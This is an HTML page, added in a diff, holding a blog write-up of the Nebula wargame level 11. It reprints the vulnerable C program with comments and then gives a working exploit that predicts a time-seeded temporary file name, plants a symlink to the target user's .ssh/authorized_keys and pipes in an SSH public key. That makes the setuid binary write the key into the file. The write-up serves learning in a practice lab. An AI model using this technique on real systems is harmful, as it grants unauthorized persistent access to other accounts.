@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en-us"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+   <meta name="description" content="The /home/flag11/flag11 binary processes standard input and executes a
+shell command.
+There are two ways of completing this level, you may wish to do both :-)
+To do this level, log in as the level11 account with the password
+level11. Files for this level can be found in /home/flag11.
+Let&rsquo;s take a look at the first function.
+  int getrand(char **path)
+  {
+       char *tmp;
+       int pid;
+       int fd;
+
+       // like random but uses a seed
+       srandom(time(NULL));
+
+       // returns a pointer to TEMP environmental variable as a string
+       tmp = getenv(&#34;TEMP&#34;);
+       // returns the process ID of the calling process
+       pid = getpid();
+
+       // they allocate a string large enough to hold the output
+       // allocate to the string  path the formatted contents of
+       // tmp/pid.A0aA0a
+       asprintf(path, &#34;%s/%d.%c%c%c%c%c%c&#34;, tmp, pid,
+              &#39;A&#39; &#43; (random() % 26), &#39;0&#39; &#43; (random() % 10),
+              &#39;a&#39; &#43; (random() % 26), &#39;A&#39; &#43; (random() % 26),
+                              &#39;0&#39; &#43; (random() % 10), &#39;a&#39; &#43; (random() % 26));
+       // opens the file (creates it if it doesn&#39;t exist) with
+       //
+       fd = open(*path, O_CREAT|O_RDWR, 0600);
+       // deletes the file
+       unlink(*path);
+       return fd;
+  }
+  void process(char *buffer, int length)
+  {
+       unsigned int key;
+       int i;
+       // we get the last 8 bits of length and use them as key
+       key = length &amp; 0xff;
+
+
+       for(i = 0; i &lt; length; i&#43;&#43;) {
+          // we XOR each character of the buffer with key
+          buffer[i] ^= key;
+          // we detract the result of the previous op from key
+          key -= buffer[i];
+       }
+
+       // executes the obfuscated command.
+       // if we reverse the process to something that
+       // decodes to /bin/sh we get shell access?
+       system(buffer);
+  }
+
+  #define CL &#34;Content-Length: &#34;
+  int main(int argc, char **argv)
+  {
+       char line[256];
+       char buf[1024];
+       char *mem;
+       int length;
+       int fd;
+       char *path;
+
+       if(fgets(line, sizeof(line), stdin) == NULL) {
+          errx(1, &#34;reading from stdin&#34;);
+       }
+
+       if(strncmp(line, CL, strlen(CL)) != 0) {
+          errx(1, &#34;invalid header&#34;);
+       }
+
+       length = atoi(line &#43; strlen(CL));
+
+       if(length &lt; sizeof(buf)) {
+          if(fread(buf, length, 1, stdin) != length) {
+               err(1, &#34;fread length&#34;);
+          }
+          process(buf, length);
+       } else {
+          int blue = length;
+          int pink;
+        // getrand returns the fd of the file created in the random path (tmp)
+
+          fd = getrand(&amp;path);
+
+          while(blue &gt; 0) {
+               printf(&#34;blue = %d, length = %d, &#34;, blue, length);
+               // pink contains some stdin
+               // i want to read to buffer, 1024 elements sized one
+               // returns the numer of elements read which is
+               // the number of elements written in the buffer.
+               pink = fread(buf, 1, sizeof(buf), stdin);
+               printf(&#34;pink = %d\n&#34;, pink);
+
+               if(pink &lt;= 0) {
+                    err(1, &#34;fread fail(blue = %d, length = %d)&#34;, blue, length);
+               }
+             // write in that fd the contents of pink
+             // that fd contains the path that was created at random
+               write(fd, buf, pink);
+
+               blue -= pink;
+          }
+
+          mem = mmap(NULL, length, PROT_READ|PROT_WRITE, MAP_PRIVATE, fd, 0);
+          if(mem == MAP_FAILED) {
+               err(1, &#34;mmap&#34;);
+          }
+          process(mem, length);
+       }
+
+}
+solution
+  #include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;fcntl.h&gt;
+#include &lt;stdio.h&gt;
+#include &lt;sys/mman.h&gt;
+
+int getrand(char **path, int pid, int time)
+    {
+         char *tmp;
+         int fd = 0;
+
+
+         srandom(time);
+         tmp = getenv(&#34;TEMP&#34;);
+
+         asprintf(path, &#34;%s/%d.%c%c%c%c%c%c&#34;, tmp, pid,
+                      &#39;A&#39; &#43; (random() % 26), &#39;0&#39; &#43; (random() % 10),
+                      &#39;a&#39; &#43; (random() % 26), &#39;A&#39; &#43; (random() % 26),
+                      &#39;0&#39; &#43; (random() % 10), &#39;a&#39; &#43; (random() % 26));
+
+
+         return fd;
+    }
+
+int main()
+{
+     char buffer[1024] = &#34;ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIL/qYSJaACrNDfJ/WxBYWaxm2kw1ejV5oTQ5CHv0qV9j rqd3@deby&#34;;
+
+     int pid;
+     int fd;
+     char* path;
+
+     // guess the next pid
+     pid = getpid() &#43; 1;
+     getrand(&amp;path,  pid, time(NULL));
+     symlink(&#34;/home/flag11/.ssh/authorized_keys&#34;, path);
+     fprintf(stdout, &#34;Content-Length: %d\n%s\n&#34;,sizeof(buffer), buffer);
+     fflush(stdout);
+
+}
+
+Create a symlink that points from tmp/randompath to  /home/flag11.ssh/authorized_keys file.
+at the exact time of the creation the authorized_keys file doesn&rsquo;t exist
+we pipe the stdout of pwn.c to flag11
+flag11 writes to the fd that points to /tmp/randompath the contents of stdin, with some weird color checks
+the reason why /tmp/path persists even though flag11 performs unlink(*path), is because /tmp is a sticky bit directory
+">  
+
+  <title>
+    
+      nebula level11
+    
+  </title>
+
+
+  <link rel="shortcut icon" type="image/x-icon" href="/" />
+  
+  
+  
+  <link rel="stylesheet" href="/css/main.18e297f9c7b534b566a0a070712181cc69b4f1155e1b8d1fe541304605c4f6ab7d7460a557a004bf67fd09787aef348cf619f6dd8d310362898a41b1465ddd4d.css" integrity="sha512-GOKX&#43;ce1NLVmoKBwcSGBzGm08RVeG40f5UEwRgXE9qt9dGClV6AEv2f9CXh67zSM9hn23Y0xA2KJikGxRl3dTQ==" />
+  
+</head>
+<body a="auto">
+        <main class="page-content" aria-label="Content">
+            <div class="w">
+                <div class="post-meta">
+                    <a href="/">..</a>
+
+                    <p>
+                        <time datetime="2026-02-11 15:29:00 &#43;0200 EET">
+                            2026-02-11
+                        </time>
+                    </p>
+                </div>
+
+<article>
+    <h1>nebula level11</h1>
+
+    
+
+    <p>The /home/flag11/flag11 binary processes standard input and executes a
+shell command.</p>
+<p>There are two ways of completing this level, you may wish to do both :-)</p>
+<p>To do this level, log in as the level11 account with the password
+level11. Files for this level can be found in /home/flag11.</p>
+<p>Let&rsquo;s take a look at the first function.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span>  <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getrand</span>(<span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>path)
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>tmp;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">int</span> pid;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">int</span> fd;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// like random but uses a seed
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#a6e22e">srandom</span>(<span style="color:#a6e22e">time</span>(NULL));
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// returns a pointer to TEMP environmental variable as a string
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       tmp <span style="color:#f92672">=</span> <span style="color:#a6e22e">getenv</span>(<span style="color:#e6db74">&#34;TEMP&#34;</span>);
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// returns the process ID of the calling process
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       pid <span style="color:#f92672">=</span> <span style="color:#a6e22e">getpid</span>();
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// they allocate a string large enough to hold the output
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#75715e">// allocate to the string  path the formatted contents of
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#75715e">// tmp/pid.A0aA0a
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#a6e22e">asprintf</span>(path, <span style="color:#e6db74">&#34;%s/%d.%c%c%c%c%c%c&#34;</span>, tmp, pid,
+</span></span><span style="display:flex;"><span>              <span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>), <span style="color:#e6db74">&#39;0&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">10</span>),
+</span></span><span style="display:flex;"><span>              <span style="color:#e6db74">&#39;a&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>), <span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>),
+</span></span><span style="display:flex;"><span>                              <span style="color:#e6db74">&#39;0&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">10</span>), <span style="color:#e6db74">&#39;a&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>));
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// opens the file (creates it if it doesn&#39;t exist) with
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#75715e">//
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       fd <span style="color:#f92672">=</span> <span style="color:#a6e22e">open</span>(<span style="color:#f92672">*</span>path, O_CREAT<span style="color:#f92672">|</span>O_RDWR, <span style="color:#ae81ff">0600</span>);
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// deletes the file
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#a6e22e">unlink</span>(<span style="color:#f92672">*</span>path);
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">return</span> fd;
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">void</span> <span style="color:#a6e22e">process</span>(<span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>buffer, <span style="color:#66d9ef">int</span> length)
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">unsigned</span> <span style="color:#66d9ef">int</span> key;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">int</span> i;
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// we get the last 8 bits of length and use them as key
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       key <span style="color:#f92672">=</span> length <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xff</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">for</span>(i <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; i <span style="color:#f92672">&lt;</span> length; i<span style="color:#f92672">++</span>) {
+</span></span><span style="display:flex;"><span>          <span style="color:#75715e">// we XOR each character of the buffer with key
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>          buffer[i] <span style="color:#f92672">^=</span> key;
+</span></span><span style="display:flex;"><span>          <span style="color:#75715e">// we detract the result of the previous op from key
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>          key <span style="color:#f92672">-=</span> buffer[i];
+</span></span><span style="display:flex;"><span>       }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#75715e">// executes the obfuscated command.
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#75715e">// if we reverse the process to something that
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#75715e">// decodes to /bin/sh we get shell access?
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>       <span style="color:#a6e22e">system</span>(buffer);
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#75715e">#define CL &#34;Content-Length: &#34;
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>  <span style="color:#66d9ef">int</span> <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">int</span> argc, <span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>argv)
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">char</span> line[<span style="color:#ae81ff">256</span>];
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">char</span> buf[<span style="color:#ae81ff">1024</span>];
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>mem;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">int</span> length;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">int</span> fd;
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>path;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">if</span>(<span style="color:#a6e22e">fgets</span>(line, <span style="color:#66d9ef">sizeof</span>(line), stdin) <span style="color:#f92672">==</span> NULL) {
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">errx</span>(<span style="color:#ae81ff">1</span>, <span style="color:#e6db74">&#34;reading from stdin&#34;</span>);
+</span></span><span style="display:flex;"><span>       }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">if</span>(<span style="color:#a6e22e">strncmp</span>(line, CL, <span style="color:#a6e22e">strlen</span>(CL)) <span style="color:#f92672">!=</span> <span style="color:#ae81ff">0</span>) {
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">errx</span>(<span style="color:#ae81ff">1</span>, <span style="color:#e6db74">&#34;invalid header&#34;</span>);
+</span></span><span style="display:flex;"><span>       }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       length <span style="color:#f92672">=</span> <span style="color:#a6e22e">atoi</span>(line <span style="color:#f92672">+</span> <span style="color:#a6e22e">strlen</span>(CL));
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>       <span style="color:#66d9ef">if</span>(length <span style="color:#f92672">&lt;</span> <span style="color:#66d9ef">sizeof</span>(buf)) {
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">if</span>(<span style="color:#a6e22e">fread</span>(buf, length, <span style="color:#ae81ff">1</span>, stdin) <span style="color:#f92672">!=</span> length) {
+</span></span><span style="display:flex;"><span>               <span style="color:#a6e22e">err</span>(<span style="color:#ae81ff">1</span>, <span style="color:#e6db74">&#34;fread length&#34;</span>);
+</span></span><span style="display:flex;"><span>          }
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">process</span>(buf, length);
+</span></span><span style="display:flex;"><span>       } <span style="color:#66d9ef">else</span> {
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">int</span> blue <span style="color:#f92672">=</span> length;
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">int</span> pink;
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e">// getrand returns the fd of the file created in the random path (tmp)
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span>          fd <span style="color:#f92672">=</span> <span style="color:#a6e22e">getrand</span>(<span style="color:#f92672">&amp;</span>path);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">while</span>(blue <span style="color:#f92672">&gt;</span> <span style="color:#ae81ff">0</span>) {
+</span></span><span style="display:flex;"><span>               <span style="color:#a6e22e">printf</span>(<span style="color:#e6db74">&#34;blue = %d, length = %d, &#34;</span>, blue, length);
+</span></span><span style="display:flex;"><span>               <span style="color:#75715e">// pink contains some stdin
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>               <span style="color:#75715e">// i want to read to buffer, 1024 elements sized one
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>               <span style="color:#75715e">// returns the numer of elements read which is
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>               <span style="color:#75715e">// the number of elements written in the buffer.
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>               pink <span style="color:#f92672">=</span> <span style="color:#a6e22e">fread</span>(buf, <span style="color:#ae81ff">1</span>, <span style="color:#66d9ef">sizeof</span>(buf), stdin);
+</span></span><span style="display:flex;"><span>               <span style="color:#a6e22e">printf</span>(<span style="color:#e6db74">&#34;pink = %d</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>, pink);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>               <span style="color:#66d9ef">if</span>(pink <span style="color:#f92672">&lt;=</span> <span style="color:#ae81ff">0</span>) {
+</span></span><span style="display:flex;"><span>                    <span style="color:#a6e22e">err</span>(<span style="color:#ae81ff">1</span>, <span style="color:#e6db74">&#34;fread fail(blue = %d, length = %d)&#34;</span>, blue, length);
+</span></span><span style="display:flex;"><span>               }
+</span></span><span style="display:flex;"><span>             <span style="color:#75715e">// write in that fd the contents of pink
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>             <span style="color:#75715e">// that fd contains the path that was created at random
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>               <span style="color:#a6e22e">write</span>(fd, buf, pink);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>               blue <span style="color:#f92672">-=</span> pink;
+</span></span><span style="display:flex;"><span>          }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>          mem <span style="color:#f92672">=</span> <span style="color:#a6e22e">mmap</span>(NULL, length, PROT_READ<span style="color:#f92672">|</span>PROT_WRITE, MAP_PRIVATE, fd, <span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">if</span>(mem <span style="color:#f92672">==</span> MAP_FAILED) {
+</span></span><span style="display:flex;"><span>               <span style="color:#a6e22e">err</span>(<span style="color:#ae81ff">1</span>, <span style="color:#e6db74">&#34;mmap&#34;</span>);
+</span></span><span style="display:flex;"><span>          }
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">process</span>(mem, length);
+</span></span><span style="display:flex;"><span>       }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><h2 id="solution">solution</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span>  <span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdlib.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;unistd.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;string.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;sys/types.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;fcntl.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdio.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;sys/mman.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">getrand</span>(<span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>path, <span style="color:#66d9ef">int</span> pid, <span style="color:#66d9ef">int</span> time)
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>         <span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>tmp;
+</span></span><span style="display:flex;"><span>         <span style="color:#66d9ef">int</span> fd <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>         <span style="color:#a6e22e">srandom</span>(time);
+</span></span><span style="display:flex;"><span>         tmp <span style="color:#f92672">=</span> <span style="color:#a6e22e">getenv</span>(<span style="color:#e6db74">&#34;TEMP&#34;</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>         <span style="color:#a6e22e">asprintf</span>(path, <span style="color:#e6db74">&#34;%s/%d.%c%c%c%c%c%c&#34;</span>, tmp, pid,
+</span></span><span style="display:flex;"><span>                      <span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>), <span style="color:#e6db74">&#39;0&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">10</span>),
+</span></span><span style="display:flex;"><span>                      <span style="color:#e6db74">&#39;a&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>), <span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>),
+</span></span><span style="display:flex;"><span>                      <span style="color:#e6db74">&#39;0&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">10</span>), <span style="color:#e6db74">&#39;a&#39;</span> <span style="color:#f92672">+</span> (<span style="color:#a6e22e">random</span>() <span style="color:#f92672">%</span> <span style="color:#ae81ff">26</span>));
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>         <span style="color:#66d9ef">return</span> fd;
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">main</span>()
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">char</span> buffer[<span style="color:#ae81ff">1024</span>] <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIL/qYSJaACrNDfJ/WxBYWaxm2kw1ejV5oTQ5CHv0qV9j rqd3@deby&#34;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">int</span> pid;
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">int</span> fd;
+</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">char</span><span style="color:#f92672">*</span> path;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>     <span style="color:#75715e">// guess the next pid
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>     pid <span style="color:#f92672">=</span> <span style="color:#a6e22e">getpid</span>() <span style="color:#f92672">+</span> <span style="color:#ae81ff">1</span>;
+</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">getrand</span>(<span style="color:#f92672">&amp;</span>path,  pid, <span style="color:#a6e22e">time</span>(NULL));
+</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">symlink</span>(<span style="color:#e6db74">&#34;/home/flag11/.ssh/authorized_keys&#34;</span>, path);
+</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">fprintf</span>(stdout, <span style="color:#e6db74">&#34;Content-Length: %d</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">%s</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>,<span style="color:#66d9ef">sizeof</span>(buffer), buffer);
+</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">fflush</span>(stdout);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><ol>
+<li>Create a symlink that points from <em>tmp/randompath to  /home/flag11</em>.ssh/authorized_keys file.</li>
+<li>at the exact time of the creation the authorized_keys file doesn&rsquo;t exist</li>
+<li>we pipe the stdout of pwn.c to flag11</li>
+<li>flag11 writes to the fd that points to /tmp/randompath the contents of stdin, with some weird color checks</li>
+<li>the reason why /tmp/path persists even though flag11 performs unlink(*path), is because /tmp is a sticky bit directory</li>
+</ol>
+
+</article>
+
+            </div>
+        </main>
+    </body></html>
